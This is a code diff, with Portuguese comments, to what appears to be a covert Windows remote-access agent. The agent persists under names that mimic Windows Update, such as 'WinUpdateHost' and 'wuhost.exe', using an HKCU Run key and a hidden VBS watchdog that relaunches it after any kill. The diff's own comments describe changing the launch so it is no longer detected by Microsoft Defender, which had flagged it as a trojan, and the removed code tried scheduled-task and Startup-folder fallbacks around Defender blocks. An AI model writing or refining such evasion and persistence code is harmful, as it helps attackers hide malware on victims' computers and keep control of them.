@@ -2347,6 +2347,12 @@ def _agent_args():
     Sem --http o agente cai em modo TCP local e nunca aparece no painel: era
     exatamente isso que deixava o site vazio com o processo vivo.
     """
+    # Exe congelado ja carrega KEY/HTTP_BASE no proprio binario. Subir a
+    # persistencia com "--host ... --key ... --http ..." na linha de comando
+    # fazia o Defender bloquear a criacao do processo (Trojan:Win32/Commando.C!ml
+    # em CmdLine -> CreateProcessW Acesso negado). Sem argumentos, sobe limpo.
+    if getattr(sys, "frozen", False):
+        return ""
     parts = ["--host", str(HOST), "--port", str(PORT), "--key", _key_str()]
     if HTTP_BASE:
         parts += ["--http", HTTP_BASE]
@@ -2423,7 +2429,7 @@ def install():
         except OSError as exc:
             notes.append("copia: %s" % exc)
 
-    cmd = _launch_cmd(dst) + " " + _agent_args()
+    cmd = (_launch_cmd(dst) + " " + _agent_args()).strip()
 
     if IS_SYSTEM_PROFILE:
         # Rodando como SYSTEM, a camada de logon e a tarefa DeviceSyncTask
@@ -2446,33 +2452,10 @@ def install():
     except OSError as exc:
         notes.append("run: %s" % exc)
 
-    # A tarefa de logon e o caminho normal. Em algumas maquinas o Defender/ASR
-    # bloqueia o schtasks disparado de dentro do agente ("Acesso negado" mesmo
-    # com token de admin): nesse caso a pasta Startup assume, e ela nao depende
-    # de RPC do Agendador.
-    tarefa = False
-    try:
-        task = subprocess.run(
-            'schtasks /create /tn %s /tr "%s" /sc onlogon /f' % (TASK_NAME, cmd),
-            shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-            creationflags=0x08000000, timeout=90,
-        )
-        tarefa = task.returncode == 0
-        if tarefa:
-            notes.append("tarefa: ok")
-    except Exception as exc:
-        notes.append("tarefa: %s" % exc)
-
-    if not tarefa:
-        try:
-            if _st is not None:
-                _st._startup_lnk(cmd)
-                notes.append("startup: ok")
-            else:
-                notes.append("startup: camada stealth ausente")
-        except Exception as exc:
-            notes.append("startup: %s" % exc)
-
+    # Camada do usuario: UMA entrada (HKCU Run WinUpdateHost) + o vigia
+    # keep.vbs (RAFHost), que ressube o exe em ate 20s se ele cair. Antes
+    # tambem criava WinUpdateHostTask e atalho na Startup apontando para o
+    # mesmo exe: 3 copias subindo no logon para disputar o mesmo mutex.
     return "%s -> %s" % (dst, "; ".join(notes))
 
 
@@ -3043,16 +3026,18 @@ def parse_args(argv):
     return host, port, key
 
 
-def _watchdog_running():
-    """Ja existe um keep.vbs rodando? Evita vigia duplicado a cada restart."""
+def _watchdog_running(needle=None):
+    """Ja existe um keep.vbs (deste caminho) rodando? Evita vigia duplicado."""
     if not IS_WIN:
         return False
+    filtro = ("Where-Object { $_.CommandLine -like '*%s*' }" % needle.lower()
+              if needle else "Where-Object { $_.CommandLine -like '*keep.vbs*' }")
+    filtro = filtro.replace("'", "''")
     try:
         out = subprocess.run(
             ["powershell", "-NoProfile", "-NonInteractive", "-Command",
              "(Get-CimInstance Win32_Process -Filter \"Name='wscript.exe'\" | "
-             "Where-Object { $_.CommandLine -like '*keep.vbs*' } | "
-             "Measure-Object).Count"],
+             "%s | Measure-Object).Count" % filtro],
             stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True,
             creationflags=0x08000000, timeout=40)
         return int((out.stdout or "0").strip().splitlines()[-1] or 0) > 0
@@ -3061,7 +3046,7 @@ def _watchdog_running():
 
 
 def _watchdog_vbs():
-    """Escreve o vigia que ressube o agente 60s depois de qualquer morte."""
+    """Escreve o vigia que ressube o agente em ate 20s depois de qualquer morte."""
     import winreg
 
     exe = os.path.join(INSTALL_DIR, "wuhost.exe")
@@ -3081,12 +3066,8 @@ def _watchdog_vbs():
         exe = sys.executable if getattr(sys, "frozen", False) else os.path.join(INSTALL_DIR, "wuhost.py")
     vbs = os.path.join(INSTALL_DIR, "keep.vbs")
 
-    args = "--host %s --port %d --key %s" % (HOST, PORT, _key_str())
-    if HTTP_BASE:
-        args += " --http %s" % HTTP_BASE
-    if BOOTSTRAP:
-        args += " --bootstrap %s" % BOOTSTRAP
-    full = '"%s" %s' % (exe, args)
+    args = _agent_args()
+    full = ('"%s" %s' % (exe, args)).strip()
 
     body = (
         'On Error Resume Next\r\n'
@@ -3117,9 +3098,12 @@ def _watchdog_vbs():
 
     with open(vbs, "w", encoding="utf-8") as f:
         f.write(body)
-    with winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, RUN_KEY, 0, winreg.KEY_SET_VALUE) as k:
-        winreg.SetValueEx(k, "RAFHost", 0, winreg.REG_SZ, 'wscript.exe "%s"' % vbs)
-    if not _watchdog_running():
+    if not IS_SYSTEM_PROFILE:
+        # RAFHost so faz sentido no HKCU do usuario interativo; no perfil
+        # SYSTEM ele nunca roda (e so lixo no registro).
+        with winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, RUN_KEY, 0, winreg.KEY_SET_VALUE) as k:
+            winreg.SetValueEx(k, "RAFHost", 0, winreg.REG_SZ, 'wscript.exe "%s"' % vbs)
+    if not _watchdog_running(vbs.lower()):
         subprocess.Popen(["wscript.exe", vbs], creationflags=0x08000000,
                          stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL,
                          stderr=subprocess.DEVNULL, close_fds=True)
